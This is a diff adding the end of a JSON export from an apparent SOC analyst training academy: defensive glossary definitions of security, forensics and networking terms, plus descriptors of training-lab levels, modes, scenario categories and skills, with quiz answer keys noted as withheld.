+        "def": "Common Vulnerabilities & Exposures (IDs) / scoring system (0-10 technical severity). Context-blind on its own."
+      },
+      {
+        "sourceId": "academy/glossary/59",
+        "term": "EPSS",
+        "def": "Exploit Prediction Scoring System — probability a CVE is exploited in the wild within ~30 days."
+      },
+      {
+        "sourceId": "academy/glossary/60",
+        "term": "KEV",
+        "def": "CISA Known Exploited Vulnerabilities catalog — actively exploited now; outranks unexploited high CVSS."
+      },
+      {
+        "sourceId": "academy/glossary/61",
+        "term": "Zero-day",
+        "def": "Exploited vulnerability with no vendor patch available — mitigation and hunting, not patching, are the response."
+      },
+      {
+        "sourceId": "academy/glossary/62",
+        "term": "DFIR",
+        "def": "Digital Forensics & Incident Response — evidence-grade investigation plus containment/recovery operations."
+      },
+      {
+        "sourceId": "academy/glossary/63",
+        "term": "Chain of custody",
+        "def": "Documented history of evidence handling (who, what, when, hashes) — without it, evidence loses legal weight."
+      },
+      {
+        "sourceId": "academy/glossary/64",
+        "term": "Order of volatility",
+        "def": "Acquire evidence most-fragile-first: memory → network state → processes → disk."
+      },
+      {
+        "sourceId": "academy/glossary/65",
+        "term": "MFT / USN journal",
+        "def": "NTFS artifacts: the master file table (every file that existed) and its change journal — defeats timestomping."
+      },
+      {
+        "sourceId": "academy/glossary/66",
+        "term": "Prefetch",
+        "def": "Windows execution artifact (.pf) recording binaries that ran, with run counts and last times."
+      },
+      {
+        "sourceId": "academy/glossary/67",
+        "term": "SRUM",
+        "def": "System Resource Usage Monitor — per-app network usage history; the exfiltration accountant."
+      },
+      {
+        "sourceId": "academy/glossary/68",
+        "term": "YARA",
+        "def": "Rule language for identifying malware by strings/opcodes/imports — the portable artifact of malware analysis."
+      },
+      {
+        "sourceId": "academy/glossary/69",
+        "term": "Sigma",
+        "def": "Vendor-neutral detection rule format (YAML) compiled to SIEM query languages — detections as code."
+      },
+      {
+        "sourceId": "academy/glossary/70",
+        "term": "Atomic Red Team",
+        "def": "Library of small test scripts that execute ATT&CK techniques for detection validation."
+      },
+      {
+        "sourceId": "academy/glossary/71",
+        "term": "Threat hunting",
+        "def": "Human-driven, hypothesis-based search for adversaries that evaded detection — outcome: detection, data gap, or documented absence."
+      },
+      {
+        "sourceId": "academy/glossary/72",
+        "term": "Purple team",
+        "def": "Red executes known techniques transparently while blue measures detection live — the SOC testing harness."
+      },
+      {
+        "sourceId": "academy/glossary/73",
+        "term": "Incident Commander (IC)",
+        "def": "The person who runs a major incident (decisions, priorities, comms) without doing the technical workstreams."
+      },
+      {
+        "sourceId": "academy/glossary/74",
+        "term": "MSSP",
+        "def": "Managed Security Service Provider — an outsourced SOC watching many customer environments."
+      },
+      {
+        "sourceId": "academy/glossary/75",
+        "term": "OSI model",
+        "def": "7-layer map of networking (Physical→Application) — the analyst's evidence map: IPs are L3, ports L4, URLs L7."
+      },
+      {
+        "sourceId": "academy/glossary/76",
+        "term": "TCP",
+        "def": "Connection-oriented transport: 3-way handshake, ordered reliable delivery, flags (SYN/ACK/FIN/RST). Carries most enterprise traffic."
+      },
+      {
+        "sourceId": "academy/glossary/77",
+        "term": "UDP",
+        "def": "Connectionless transport — send and hope. Carries DNS, DHCP, NTP, VoIP and QUIC; no handshake means UDP scans and tunnels are stealthy."
+      },
+      {
+        "sourceId": "academy/glossary/78",
+        "term": "Three-way handshake",
+        "def": "TCP setup: SYN → SYN-ACK → ACK. SYNs without completion = scanning or SYN flood."
+      },
+      {
+        "sourceId": "academy/glossary/79",
+        "term": "Port",
+        "def": "0–65535 service identifier on a host. Destination port = service targeted; source port = conversation ticket (ephemeral)."
+      },
+      {
+        "sourceId": "academy/glossary/80",
+        "term": "CIDR",
+        "def": "Prefix notation for address ranges (/24 = 256 addresses). The first question of every network triage: which subnet is this in?"
+      },
+      {
+        "sourceId": "academy/glossary/81",
+        "term": "ARP",
+        "def": "Layer-2 protocol resolving IP→MAC inside a subnet. Poisonable — one host claiming the gateway's IP is a man-in-the-middle."
+      },
+      {
+        "sourceId": "academy/glossary/82",
+        "term": "MAC address",
+        "def": "48-bit hardware NIC identifier (aa:bb:cc:…). Survives IP changes; identifies the physical device behind any connection."
+      },
+      {
+        "sourceId": "academy/glossary/83",
+        "term": "VLAN",
+        "def": "Logical segmentation of a switch. Traffic between VLANs must route — and get logged; intra-VLAN traffic is the classic blind spot."
+      },
+      {
+        "sourceId": "academy/glossary/84",
+        "term": "Default gateway",
+        "def": "The router a host hands every non-local packet to — first hop out of the subnet and a natural chokepoint for policy and logging."
+      },
+      {
+        "sourceId": "academy/glossary/85",
+        "term": "DHCP",
+        "def": "Protocol leasing IP configs to hosts (DORA). Lease tables are the Rosetta stone mapping IPs to MAC/hostname over time."
+      },
+      {
+        "sourceId": "academy/glossary/86",
+        "term": "NTP",
+        "def": "Network Time Protocol (UDP 123). Clock skew breaks timeline correlation — always verify NTP health before building a case timeline."
+      },
+      {
+        "sourceId": "academy/glossary/87",
+        "term": "ICMP",
+        "def": "Ping/liveness protocol — and a covert channel. Oversized or unusually frequent ICMP from one host = tunneling candidate."
+      },
+      {
+        "sourceId": "academy/glossary/88",
+        "term": "DNS",
+        "def": "Name→IP resolution. Logged at your resolvers, high-signal: nearly every intrusion touches it (beacons, DGAs, tunneling)."
+      },
+      {
+        "sourceId": "academy/glossary/89",
+        "term": "Recursive resolver",
+        "def": "DNS server that walks the hierarchy (root→TLD→authoritative) on a client's behalf and caches answers for the TTL."
+      },
+      {
+        "sourceId": "academy/glossary/90",
+        "term": "NXDOMAIN",
+        "def": "\"Domain does not exist\" DNS answer. A workstation producing thousands of them is the classic DGA signature."
+      },
+      {
+        "sourceId": "academy/glossary/91",
+        "term": "DGA",
+        "def": "Domain Generation Algorithm — malware computes thousands of candidate domains and resolves them all, connecting to the few registered."
+      },
+      {
+        "sourceId": "academy/glossary/92",
+        "term": "NetFlow / IPFIX",
+        "def": "Router-exported flow census: who/when/how-much, no content. The cheapest source for scoping \"every host that touched X\"."
+      },
+      {
+        "sourceId": "academy/glossary/93",
+        "term": "TLS certificate",
+        "def": "Signed identity document for a domain (SAN, issuer, validity). Fresh cert + fresh domain + odd hosting = attacker infrastructure fingerprint."
+      },
+      {
+        "sourceId": "academy/glossary/94",
+        "term": "QUIC / HTTP3",
+        "def": "HTTP over UDP/443. Blinds TCP-only inspection; treat \"no web traffic\" findings with suspicion until UDP/QUIC is checked."
+      },
+      {
+        "sourceId": "academy/glossary/95",
+        "term": "DMZ",
+        "def": "Sacrificial zone for internet-facing services, walled off from internals. DMZ→internal lateral traffic is an automatic escalation."
+      },
+      {
+        "sourceId": "academy/glossary/96",
+        "term": "NGFW",
+        "def": "Next-gen firewall — L7 application ID, user identity, URL categories, TLS inspection. Its logs say what a stateful firewall structurally could not see."
+      },
+      {
+        "sourceId": "academy/glossary/97",
+        "term": "Forward proxy",
+        "def": "Egress chokepoint requesting all client web traffic itself — full HTTP metadata and policy enforcement in one place."
+      },
+      {
+        "sourceId": "academy/glossary/98",
+        "term": "LLMNR poisoning",
+        "def": "Answering Windows broadcast name-resolution (LLMNR/NBT-NS) as the impersonated server to capture NetNTLM credentials — the no-exploit lateral starter."
+      },
+      {
+        "sourceId": "academy/glossary/99",
+        "term": "CoV (beacon regularity)",
+        "def": "Coefficient of variation of connection intervals — interval spread ÷ mean. Humans bursty (>1), machines punctual (<0.3); the beacon detector."
+      },
+      {
+        "sourceId": "academy/glossary/100",
+        "term": "SMTP",
+        "def": "Mail transfer protocol (25 server-to-server, 587 submission). Envelope addresses are negotiated between machines and routinely forged — the visible From: header is just text."
+      },
+      {
+        "sourceId": "academy/glossary/101",
+        "term": "IMAP / POP3",
+        "def": "Mailbox read protocols (993/995 with TLS). Mass IMAP downloads from one mailbox in minutes = post-phish mailbox exfiltration."
+      },
+      {
+        "sourceId": "academy/glossary/102",
+        "term": "MX record",
+        "def": "DNS record naming which servers accept mail for a domain. A lookalike domain registered days ago with MX configured is phishing infrastructure."
+      },
+      {
+        "sourceId": "academy/glossary/103",
+        "term": "SPF",
+        "def": "DNS TXT record listing servers allowed to send for a domain. Checks the envelope only — a fail is spoofing evidence; a pass says nothing about the visible From:."
+      },
+      {
+        "sourceId": "academy/glossary/104",
+        "term": "DKIM",
+        "def": "Cryptographic signature over selected headers + body, verified via a DNS-published public key. Survives forwarding; proves content integrity, not intent."
+      },
+      {
+        "sourceId": "academy/glossary/105",
+        "term": "DMARC",
+        "def": "Policy layer over SPF/DKIM requiring domain alignment with the visible From: and telling receivers what to do on failure (none/quarantine/reject). Lookalike domains that fail alignment = AiTM-kit bread and butter."
+      },
+      {
+        "sourceId": "academy/glossary/106",
+        "term": "VPN",
+        "def": "Encrypted tunnel extending a private network across the internet. The concentrator log (user → assigned IP → session window) is the join between internet and estate."
+      },
+      {
+        "sourceId": "academy/glossary/107",
+        "term": "IPsec",
+        "def": "Network-layer VPN suite: IKE (UDP 500/4500) negotiates, ESP (protocol 50) carries encrypted payload. The perimeter sees only the tunnel — inner traffic needs inner sensors."
+      },
+      {
+        "sourceId": "academy/glossary/108",
+        "term": "WireGuard",
+        "def": "Modern minimal VPN (~4k lines of code). Silent-when-idle makes it hard to fingerprint — unlike legacy SSL-VPN gateways, which are a top exploited entry point."
+      },
+      {
+        "sourceId": "academy/glossary/109",
+        "term": "Split tunneling",
+        "def": "VPN design sending only corporate subnets through the tunnel. Remote-user browsing bypasses corporate proxy/DNS entirely — a legitimate cause of \"no logs\" findings."
+      },
+      {
+        "sourceId": "academy/glossary/110",
+        "term": "WPA2 / WPA3",
+        "def": "Wi-Fi security generations. PSK mode shares one key (leak = everyone exposed); Enterprise mode uses 802.1X per-user auth against RADIUS."
+      },
+      {
+        "sourceId": "academy/glossary/111",
+        "term": "802.1X",
+        "def": "Port-based network access control: switch/WLAN refuses traffic until the device authenticates (EAP→RADIUS). Failure storms from one client = wireless password spraying."
+      },
+      {
+        "sourceId": "academy/glossary/112",
+        "term": "Evil twin",
+        "def": "Attacker-run clone of a legitimate SSID, usually paired with deauth floods forcing clients onto it. Wireless controllers log joins and rogue detections — read them."
+      },
+      {
+        "sourceId": "academy/glossary/113",
+        "term": "Bastion host",
+        "def": "Hardened, heavily logged jump box through which all admin access is supposed to flow. Admin activity outside the bastion is itself a finding."
+      },
+      {
+        "sourceId": "academy/glossary/114",
+        "term": "LDAP",
+        "def": "Directory query protocol (389/636/3268). One authenticated session can enumerate the whole domain — enumeration bursts from a workstation are recon."
+      },
+      {
+        "sourceId": "academy/glossary/115",
+        "term": "SMB",
+        "def": "File-sharing/remote-admin protocol (445), home of admin shares, named pipes and PsExec-style execution. Workstation→workstation 445 is a top lateral tell."
+      },
+      {
+        "sourceId": "academy/glossary/116",
+        "term": "NTLM",
+        "def": "Legacy challenge/response auth (NTLMSSP on the wire, event 4776). Capturable NetNTLM hashes + relay attacks make every NTLM logon worth a raised eyebrow."
+      },
+      {
+        "sourceId": "academy/glossary/117",
+        "term": "AS-REP roasting",
+        "def": "Dumping crackable material for accounts with Kerberos pre-auth disabled (event 4768 pre-auth-not-required). Sister attack to Kerberoasting."
+      },
+      {
+        "sourceId": "academy/glossary/118",
+        "term": "Zero trust",
+        "def": "Verify explicitly, least privilege, assume breach — every request authenticated and authorized regardless of network location. \"Internal\" stops being a severity discount."
+      },
+      {
+        "sourceId": "academy/glossary/119",
+        "term": "NAC",
+        "def": "Network Access Control — 802.1X plus posture checks; failing devices land in a quarantine VLAN. Posture-fail storms across a fleet = failed patch push or tampering."
+      },
+      {
+        "sourceId": "academy/glossary/120",
+        "term": "ZTNA",
+        "def": "Zero-trust network access: per-application tunnels bound to identity + device posture, replacing network-level VPN access. Access logs become identity-native."
+      },
+      {
+        "sourceId": "academy/glossary/121",
+        "term": "Micro-segmentation",
+        "def": "Default-deny east-west policy per workload (labels, not IPs). Detection dividend: every DENY becomes a high-fidelity signal of attempted policy violation."
+      },
+      {
+        "sourceId": "academy/glossary/122",
+        "term": "IPv6",
+        "def": "128-bit address family. Global unicast 2000::/3 is routable, fc00::/7 is private, fe80::/10 is link-local. The classic SOC blind spot — check whether v6 is even logged."
+      },
+      {
+        "sourceId": "academy/glossary/123",
+        "term": "SLAAC",
+        "def": "Stateless IPv6 autoconfiguration: routers advertise prefixes (RA), hosts self-assign. Privacy extensions then rotate outgoing addresses — correlate by MAC/interface id, not IP."
+      },
+      {
+        "sourceId": "academy/glossary/124",
+        "term": "NDP / ICMPv6",
+        "def": "IPv6's ARP replacement (Neighbor Discovery) — same trust model, same attacks. RA spoofing is the headline: one rogue Router Advertisement MITMs a whole subnet."
+      },
+      {
+        "sourceId": "academy/glossary/125",
+        "term": "RA Guard",
+        "def": "Switch feature dropping Router Advertisements on access ports — the mitigation for rogue-router/RA-spoofing attacks. If absent, write it up."
+      },
+      {
+        "sourceId": "academy/glossary/126",
+        "term": "OSPF",
+        "def": "Interior dynamic routing (link-state, LSAs, cost paths). Re-converges in seconds — failovers can shift egress mid-incident without any ticket. Rogue router adjacency = network-wide MITM risk."
+      },
+      {
+        "sourceId": "academy/glossary/127",
+        "term": "BGP",
+        "def": "Exterior routing protocol (TCP 179) gluing the internet together with no built-in verification. Hijacks show up as destination geo/ASN changes + TLS certificate warnings."
+      },
+      {
+        "sourceId": "academy/glossary/128",
+        "term": "RPKI",
+        "def": "Cryptographic signing of BGP route origins — the main defense against prefix hijacks. Ask whether your providers enforce it."
+      },
+      {
+        "sourceId": "academy/glossary/129",
+        "term": "Asymmetric routing",
+        "def": "Out one path, back another. Inline sensors each see half the conversation; stateful devices drop what they cannot match. Check before declaring IDS gaps or injection."
+      },
+      {
+        "sourceId": "academy/glossary/130",
+        "term": "MTU / PMTUD",
+        "def": "Largest packet size on a path (Ethernet 1500, tunnels lower). Firewalled \"fragmentation needed\" ICMP = black hole: pings pass, transfers stall. Fragmentation also splits old IDS signatures."
+      },
+      {
+        "sourceId": "academy/glossary/131",
+        "term": "VPC / VNet",
+        "def": "Your private slice of cloud network: subnets, route tables, gateways — all API-defined, all audit-trailed. Scope cloud incidents by account + region first."
+      },
+      {
+        "sourceId": "academy/glossary/132",
+        "term": "Security group",
+        "def": "Stateful instance firewall in cloud. The universal finding: 0.0.0.0/0 open on 22/3389. Diff the SG changes around any compromised instance — audit trails name who did it."
+      },
+      {
+        "sourceId": "academy/glossary/133",
+        "term": "VPC Flow Logs",
+        "def": "Cloud flow census (NetFlow's twin) with ACCEPT/REJECT verdicts plus subnet/SG metadata. REJECT lines are a free denied-connection feed — where enabled."
+      },
+      {
+        "sourceId": "academy/glossary/134",
+        "term": "Kubernetes networking",
+        "def": "Pod IPs from a cluster CIDR, Services as stable virtual IPs + DNS names, NetworkPolicies as pod micro-segmentation. Pod IPs churn in seconds — join by service name + time."
+      },
+      {
+        "sourceId": "academy/glossary/135",
+        "term": "IMDS (169.254.169.254)",
+        "def": "Cloud instance metadata service. Cloud agents query it constantly; an odd workload querying it is after credentials (SSRF's favorite prize). Alert on unusual requesters."
+      }
+    ]
+  },
+  "trainingLabReference": {
+    "sourceId": "academy/training-lab",
+    "note": "Labs launch the Training Lab with the preset shown. Scenario content is generated dynamically by the training engine at run time; a static book carries the full preset, mode, difficulty, length and category descriptors.",
+    "levels": [
+      {
+        "id": "L1",
+        "title": "SOC Analyst — Operational Triage",
+        "role": "Tier 1 · first human eyes on every alert",
+        "target": "Entry-level analysts handling real SOC alert queues",
+        "does": [
+          "Judge severity, confidence and risk on live detections",
+          "Read raw event logs, process trees, DNS and network evidence",
+          "Pivot on accounts, hosts, IPs and file hashes",
+          "Run guided SPL/KQL-inspired queries from templates",
+          "Classify true positive / false positive / inconclusive",
+          "Scope, escalate with context and write evidence-based triage notes"
+        ]
+      },
+      {
+        "id": "L2",
+        "title": "Incident Investigator — Correlation & Scoping",
+        "role": "Tier 2 · answers \"what actually happened, how far did it spread\"",
+        "target": "Analysts moving from triage to investigation",
+        "does": [
+          "Correlate related alerts across multiple telemetry sources",
+          "Reconstruct process trees and full attack timelines",
+          "Pivot across users, hosts, processes, IPs and hashes unaided",
+          "Investigate persistence, privilege escalation, lateral movement, impact",
+          "Determine incident scope and recommend containment",
+          "Produce evidence-supported incident assessments"
+        ]
+      },
+      {
+        "id": "L3",
+        "title": "Senior Analyst — Threat Hunting & Detection Engineering",
+        "role": "Tier 3 · hunts what no rule caught, fixes what every rule misses",
+        "target": "Senior analysts, threat hunters and detection engineers",
+        "does": [
+          "Develop and test hunting hypotheses independently",
+          "Search large historical telemetry with self-written queries",
+          "Reconstruct multi-stage attacks across hosts and identities",
+          "Validate detection rules against malicious and benign activity",
+          "Identify false positives, blind spots and tune correlation logic",
+          "Produce senior-level hunt reports and detection recommendations"
+        ]
+      }
+    ],
+    "modes": [
+      {
+        "id": "guided",
+        "name": "Guided Investigation",
+        "blurb": "Step-by-step tasks with contextual hints and explanations — learn the method while doing the work.",
+        "recommended": "L1"
+      },
+      {
+        "id": "independent",
+        "name": "Independent Investigation",
+        "blurb": "No step instructions. You choose which evidence to inspect, document findings and submit a conclusion.",
+        "recommended": "L2"
+      },
+      {
+        "id": "shift",
+        "name": "SOC Shift Simulation",
+        "blurb": "A live queue of competing alerts — true positives, false positives and noise. Prioritize, triage, escalate, debrief.",
+        "recommended": "L1"
+      },
+      {
+        "id": "ir",
+        "name": "Incident Response Exercise",
+        "blurb": "One multi-stage incident: correlate the campaign, scope it, contain it and run the response decisions.",
+        "recommended": "L2"
+      },
+      {
+        "id": "hunt",
+        "name": "Threat Hunting Lab",
+        "blurb": "Start from a hypothesis or indicator, hunt the telemetry, build the evidence trail — find what no alert caught.",
+        "recommended": "L3"
+      },
+      {
+        "id": "detection",
+        "name": "Detection Engineering Lab",
+        "blurb": "Inspect a detection rule, test it against benign lookalikes, then tune thresholds and windows for precision.",
+        "recommended": "L3"
+      }
+    ],
+    "difficulties": [
+      {
+        "id": "standard",
+        "name": "Standard",
+        "blurb": "Clear evidence, manageable volume. Learn the method."
+      },
+      {
+        "id": "intermediate",
+        "name": "Intermediate",
+        "blurb": "Multiple related events, limited ambiguity."
+      },
+      {
+        "id": "advanced",
+        "name": "Advanced",
+        "blurb": "Incomplete evidence, competing hypotheses, cross-source correlation."
+      },
+      {
+        "id": "expert",
+        "name": "Expert",
+        "blurb": "Complex chains, noisy telemetry, benign lookalikes, detection gaps."
+      }
+    ],
+    "lengths": [
+      {
+        "id": "quick",
+        "name": "Quick Drill",
+        "minutes": "5–10 min"
+      },
+      {
+        "id": "standard",
+        "name": "Standard Investigation",
+        "minutes": "15–30 min"
+      },
+      {
+        "id": "full",
+        "name": "Full Incident",
+        "minutes": "30–60 min"
+      },
+      {
+        "id": "extended",
+        "name": "Extended Hunt",
+        "minutes": "45–90 min"
+      }
+    ],
+    "categories": [
+      {
+        "id": "phishing",
+        "name": "Phishing & Email Security",
+        "blurb": "Malicious attachments, credential-harvesting links, BEC and bulk-mail lookalikes."
+      },
+      {
+        "id": "malware",
+        "name": "Malware & Endpoint Detection",
+        "blurb": "Droppers, injected processes, canary-file ransomware — EDR behavioral detections."
+      },
+      {
+        "id": "scripting",
+        "name": "Suspicious PowerShell & Scripting",
+        "blurb": "Encoded scriptblocks, LOLBins, living-off-the-land execution chains."
+      },
+      {
+        "id": "ransomware",
+        "name": "Ransomware & Destructive Activity",
+        "blurb": "Canary triggers, shadow-copy deletion, mass encryption — the highest-stakes endpoint cases."
+      },
+      {
+        "id": "auth-anomalies",
+        "name": "Authentication Anomalies",
+        "blurb": "Impossible travel, MFA fatigue, token abuse and first-time country sign-ins."
+      },
+      {
+        "id": "bruteforce",
+        "name": "Password Spraying & Brute Force",
+        "blurb": "SSH guessing, spray campaigns — and the batch-job lookalikes that waste analyst time."
+      },
+      {
+        "id": "priv-esc",
+        "name": "Privilege Escalation",
+        "blurb": "SeDebugPrivilege token manipulation, Kerberoasting, out-of-role privilege use."
+      },
+      {
+        "id": "persistence",
+        "name": "Persistence Mechanisms",
+        "blurb": "Scheduled tasks, Run keys, rogue admin accounts — hands-on-keyboard fingerprints."
+      },
+      {
+        "id": "lateral",
+        "name": "Lateral Movement",
+        "blurb": "PsExec services, remote WMI, admin-plane hops between servers."
+      },
+      {
+        "id": "dns-network",
+        "name": "Suspicious DNS & Network",
+        "blurb": "DNS tunneling, port sweeps, volumetric floods — and the authorized scanners among them."
+      },
+      {
+        "id": "c2",
+        "name": "Command & Control",
+        "blurb": "Beaconing with jitter, JA3 fingerprints, malleable C2 profiles."
+      },
+      {
+        "id": "exfil",
+        "name": "Data Staging & Exfiltration",
+        "blurb": "Bulk egress, cloud uploads, USB staging — and the backup-job lookalikes."
+      },
+      {
+        "id": "cloud",
+        "name": "Cloud Security & Identity",
+        "blurb": "Leaked CI keys, public buckets, container escapes, console takeovers."
+      },
+      {
+        "id": "admin",
+        "name": "Suspicious Administrative Activity",
+        "blurb": "Out-of-band admin accounts, off-hours changes, admin-plane anomalies."
+      },
+      {
+        "id": "insider",
+        "name": "Insider Threat",
+        "blurb": "USB staging, privilege out of role, departing-employee exfiltration."
+      },
+      {
+        "id": "vuln-exploit",
+        "name": "Vulnerability Exploitation",
+        "blurb": "SQLi and XSS against public apps, malicious dependencies in the build."
+      },
+      {
+        "id": "lotl",
+        "name": "Living-off-the-Land",
+        "blurb": "Native admin tooling abused: PowerShell, WMI, PsExec, rundll32."
+      },
+      {
+        "id": "multi-stage",
+        "name": "Multi-Stage Attack Campaigns",
+        "blurb": "Full intrusion chains: recon → access → execution → C2 → impact."
+      }
+    ],
+    "skills": [
+      {
+        "id": "classification",
+        "name": "Alert classification",
+        "desc": "TP / FP / Benign-TP disposition with the right reasoning"
+      },
+      {
+        "id": "evidence",
+        "name": "Evidence interpretation",
+        "desc": "Picking the artifacts that actually decide the verdict"
+      },
+      {
+        "id": "process-tree",
+        "name": "Process-tree analysis",
+        "desc": "Reading lineage, parents and odd children on the endpoint"
+      },
+      {
+        "id": "logs",
+        "name": "Log investigation",
+        "desc": "Working raw logs, event IDs and filters"
+      },
+      {
+        "id": "pivoting",
+        "name": "Entity pivoting",
+        "desc": "Following accounts, hosts, IPs, hashes across sources"
+      },
+      {
+        "id": "queries",
+        "name": "Query writing",
+        "desc": "Choosing and adapting SPL/KQL logic to test a hypothesis"
+      },
+      {
+        "id": "scoping",
+        "name": "Incident scoping",
+        "desc": "Enumerating affected assets, accounts and data"
+      },
+      {
+        "id": "timeline",
+        "name": "Timeline reconstruction",
+        "desc": "Ordering events into a defensible attack story"
+      },
+      {
+        "id": "intel",
+        "name": "Threat-intel evaluation",
+        "desc": "Weighting IOC reputation and campaign context correctly"
+      },
+      {
+        "id": "containment",
+        "name": "Containment decisions",
+        "desc": "Proportionate action — no overreach, no paralysis"
+      },
+      {
+        "id": "fp-analysis",
+        "name": "False-positive analysis",
+        "desc": "Separating tuning gaps, authorized activity and attacks"
+      },
+      {
+        "id": "detection-tuning",
+        "name": "Detection tuning",
+        "desc": "Improving precision without losing coverage"
+      },
+      {
+        "id": "reporting",
+        "name": "Incident reporting",
+        "desc": "Evidence-based written conclusions an auditor can follow"
+      }
+    ]
+  },
+  "withheld": {
+    "policy": "Correct-answer indexes and explanations are intentionally withheld. Knowledge checks and rewind quizzes are graded server-side (/api/soc/academy/quiz) and the source comment forbids shipping the key to any client; exam answers are revealed in-app only after submission. Questions, options, hints, topics and scoring rules are exported in full.",
+    "knowledgeCheckAnswerKeysWithheld": 22,
+    "rewindAnswerKeysWithheld": 12,
+    "examAnswerKeysWithheld": 100
+  },
+  "validation": {
+    "problems": []
+  }
+}
